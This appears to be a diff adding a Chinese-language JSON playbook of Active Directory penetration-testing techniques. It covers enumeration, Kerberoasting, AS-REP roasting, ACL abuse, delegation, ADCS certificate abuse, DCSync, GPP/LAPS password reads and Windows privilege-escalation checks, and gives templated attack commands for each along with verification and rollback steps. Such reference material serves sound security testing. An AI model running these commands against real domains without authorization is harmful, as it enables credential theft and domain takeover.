@@ -1,0 +1,185 @@
+[
+  {
+    "title": "AD 初始枚举：域/用户/组/信任",
+    "description": "用低权限域账号快速建立域结构、用户组、SPN、信任与可达服务清单，作为后续攻击路径输入。",
+    "detail": "步骤：1) 确认域与 DC（whoami /fqdn、nltest /dsgetdc）；2) LDAP 枚举用户/组/计算机/GPO/信任；3) BloodHound 采集 ACL/会话/委派；4) 标记高价值组（Domain Admins/Enterprise Admins/Account Operators/Backup Operators）。验证：枚举结果与 ADUC/ldapsearch 交叉一致。误报：旧对象/禁用账号/测试 OU。",
+    "commands": [
+      "nltest /dsgetdc:{{DOMAIN}}",
+      "ldapsearch -x -H ldap://{{DC}} -D '{{USER}}@{{DOMAIN}}' -w '{{PASS}}' -b 'dc={{DOMAIN_DN}}' '(objectClass=user)' sAMAccountName memberOf",
+      "bloodhound-python -u '{{USER}}' -p '{{PASS}}' -d '{{DOMAIN}}' -ns {{DC}} -c All"
+    ],
+    "tags": [
+      "ad",
+      "windows",
+      "enum",
+      "bloodhound",
+      "recon"
+    ],
+    "layer": "infra",
+    "confidence": "observed",
+    "source": "https://attack.mitre.org/tactics/TA0007/"
+  },
+  {
+    "title": "Kerberoast：SPN 账号离线破解",
+    "description": "枚举带 SPN 的服务账号，请求 TGS 并离线评估口令强度，避免在线爆破锁定。",
+    "detail": "步骤：1) 枚举 SPN（setspn/GetUserSPNs）；2) 请求 TGS 并保存 hashcat 格式；3) 离线字典/规则破解；4) 用命中口令验证可达服务。验证：TGS 可请求且离线破解出明文。误报：服务账号使用强随机口令/托管服务账号(gMSA)。",
+    "commands": [
+      "GetUserSPNs.py '{{DOMAIN}}/{{USER}}:{{PASS}}' -dc-ip {{DC}} -request -outputfile spn.txt",
+      "hashcat -m 13100 spn.txt /usr/share/wordlists/rockyou.txt"
+    ],
+    "tags": [
+      "ad",
+      "kerberos",
+      "kerberoast",
+      "credential"
+    ],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://attack.mitre.org/techniques/T1558/003/"
+  },
+  {
+    "title": "AS-REP Roast：无预认证账号",
+    "description": "枚举不需要 Kerberos 预认证的账号，获取 AS-REP 并离线破解。",
+    "detail": "步骤：1) 枚举 `userAccountControl` 含 DONT_REQ_PREAUTH 的账号；2) 请求 AS-REP；3) 离线破解；4) 验证登录。验证：AS-REP 可获取且破解出明文。误报：账号已禁用/口令强随机。",
+    "commands": [
+      "GetNPUsers.py '{{DOMAIN}}/' -dc-ip {{DC}} -usersfile users.txt -format hashcat -outputfile asrep.txt -no-pass",
+      "hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt"
+    ],
+    "tags": [
+      "ad",
+      "kerberos",
+      "asrep",
+      "credential"
+    ],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://attack.mitre.org/techniques/T1558/004/"
+  },
+  {
+    "title": "ACL 滥用：GenericAll/WriteDACL/GenericWrite",
+    "description": "用 BloodHound 找可写 ACL 路径，评估能否重置口令/添加组成员/注册 SPN，形成域内提权链。",
+    "detail": "步骤：1) BloodHound 查 GenericAll/WriteDACL/GenericWrite/ForceChangePassword 边；2) 确认源主体对目标对象的实际权限；3) 用最小动作验证（改测试账号口令/加测试组）；4) 还原变更。验证：权限变更生效且可撤销。误报：继承权限/拒绝 ACE/对象受保护。",
+    "commands": [
+      "bloodhound-python -u '{{USER}}' -p '{{PASS}}' -d '{{DOMAIN}}' -ns {{DC}} -c ACL",
+      "python3 -c \"print('use BloodHound path: {{PATH}}')\""
+    ],
+    "tags": [
+      "ad",
+      "acl",
+      "bloodhound",
+      "privesc"
+    ],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://attack.mitre.org/techniques/T1098/"
+  },
+  {
+    "title": "委派：非约束/约束/RBCD",
+    "description": "检查用户/计算机委派配置，评估可否伪装高权限用户访问目标服务。",
+    "detail": "步骤：1) 枚举 TrustedForDelegation/msDS-AllowedToDelegateto/msDS-AllowedToActOnBehalfOfOtherIdentity；2) 区分非约束/约束/RBCD；3) 在测试环境用 S4U2Self/S4U2Proxy 验证；4) 记录可达服务。验证：获得目标服务票据/访问。误报：委派已禁用/目标服务未开放。",
+    "commands": [
+      "Get-DomainUser -TrustedToAuth -Properties samaccountname,msds-allowedtodelegateto",
+      "findDelegation.py '{{DOMAIN}}/{{USER}}:{{PASS}}' -dc-ip {{DC}}"
+    ],
+    "tags": [
+      "ad",
+      "delegation",
+      "kerberos",
+      "privesc"
+    ],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://attack.mitre.org/techniques/T1134/003/"
+  },
+  {
+    "title": "ADCS：ESC1/ESC8 证书攻击面",
+    "description": "用 certipy 枚举证书模板与 CA 配置，识别可请求高权限证书或 NTLM 中继的 ADCS 配置。",
+    "detail": "步骤：1) `certipy find -vulnerable` 枚举模板/CA；2) 重点看 ESC1（客户端可指定 SAN）、ESC8（HTTP 端点 NTLM 中继）、ESC11；3) 在测试环境申请测试证书；4) 用证书认证并验证权限；5) 记录模板/CA/权限。验证：证书可用于目标服务认证。误报：模板需审批/CA 已加固。",
+    "commands": [
+      "certipy find -u '{{USER}}@{{DOMAIN}}' -p '{{PASS}}' -dc-ip {{DC}} -vulnerable",
+      "certipy req -u '{{USER}}@{{DOMAIN}}' -p '{{PASS}}' -ca '{{CA}}' -template '{{TEMPLATE}}' -upn '{{TARGET_UPN}}'"
+    ],
+    "tags": [
+      "ad",
+      "adcs",
+      "certipy",
+      "privesc"
+    ],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://attack.mitre.org/techniques/T1649/"
+  },
+  {
+    "title": "DCSync：复制权限验证",
+    "description": "确认账号是否具备目录复制权限（DS-Replication-Get-Changes），只导出最小证明集。",
+    "detail": "前置：已获得具备复制权限的账号（常为域管/Exchange/特定 ACL）。步骤：1) 用 secretsdump 触发 DCSync；2) 只导出测试/最小账号 hash 作为证明；3) 记录权限来源。验证：成功获取域内账号 hash。误报：权限不足/DC 限制。",
+    "commands": [
+      "secretsdump.py '{{DOMAIN}}/{{USER}}:{{PASS}}@{{DC}}' -just-dc-user '{{TEST_USER}}' -outputfile dcsync.txt"
+    ],
+    "tags": [
+      "ad",
+      "dcsync",
+      "credential",
+      "domain"
+    ],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://attack.mitre.org/techniques/T1003/006/"
+  },
+  {
+    "title": "GPP/cpassword 与 LAPS 读取",
+    "description": "检查 SYSVOL 中的 GPP 密码、LAPS 属性与可读凭据，评估本地管理员口令泄露。",
+    "detail": "步骤：1) 搜索 SYSVOL 的 Groups.xml/Services.xml/ScheduledTasks.xml 中 cpassword；2) 用 gpp-decrypt 解密；3) 读取 ms-Mcs-AdmPwd（需权限）；4) 验证本地管理员登录。验证：解密/读取成功并可登录测试主机。误报：cpassword 已轮换/LAPS 权限已收紧。",
+    "commands": [
+      "find /mnt/sysvol -iname 'Groups.xml' -o -iname 'Services.xml' 2>/dev/null | head",
+      "gpp-decrypt '{{CPASSWORD}}'",
+      "ldapsearch -x -H ldap://{{DC}} -D '{{USER}}@{{DOMAIN}}' -w '{{PASS}}' -b 'dc={{DOMAIN_DN}}' '(ms-Mcs-AdmPwd=*)' ms-Mcs-AdmPwd"
+    ],
+    "tags": [
+      "ad",
+      "gpp",
+      "laps",
+      "credential"
+    ],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://attack.mitre.org/techniques/T1552/006/"
+  },
+  {
+    "title": "Windows 本机提权核查清单",
+    "description": "按权限/服务/计划任务/凭据/内核顺序检查 Windows 主机提权面，优先低风险证明。",
+    "detail": "顺序：1) whoami /priv（SeImpersonate/SeAssignPrimaryToken/SeBackup/SeDebug）；2) 未引号服务路径/可写服务目录；3) 计划任务/启动项可写；4) 注册表 AutoRun/AlwaysInstallElevated；5) 已保存凭据（cmdkey/DPAPI/浏览器）；6) 内核/驱动版本匹配 CVE。验证：获得 SYSTEM/管理员并记录路径。误报：权限已收紧/服务不可写。",
+    "commands": [
+      "whoami /priv; whoami /groups",
+      "cmdkey /list; reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
+      "wmic service get name,displayname,pathname,startmode | findstr /i /v 'C:\\\\Windows\\\\'"
+    ],
+    "tags": [
+      "windows",
+      "privesc",
+      "local",
+      "checklist"
+    ],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://attack.mitre.org/tactics/TA0004/"
+  },
+  {
+    "title": "AD 攻击路径证据与边界",
+    "description": "把 AD 攻击链的每步权限、票据、对象变更与还原记录成可复核证据，避免只报“拿到域管”。",
+    "detail": "每条路径记录：源主体/目标对象/权限边/利用命令/时间/票据或证书指纹/变更前后值/还原结果。验证：换人按记录可复现且可回滚。误报：权限继承/临时组/测试对象。",
+    "commands": [
+      "Get-ADUser '{{USER}}' -Properties MemberOf,msDS-AllowedToDelegateTo | Format-List",
+      "certutil -dump {{CERT}} | head -40"
+    ],
+    "tags": [
+      "ad",
+      "evidence",
+      "report",
+      "boundary"
+    ],
+    "layer": "evidence",
+    "confidence": "observed",
+    "source": "https://attack.mitre.org/"
+  }
+]
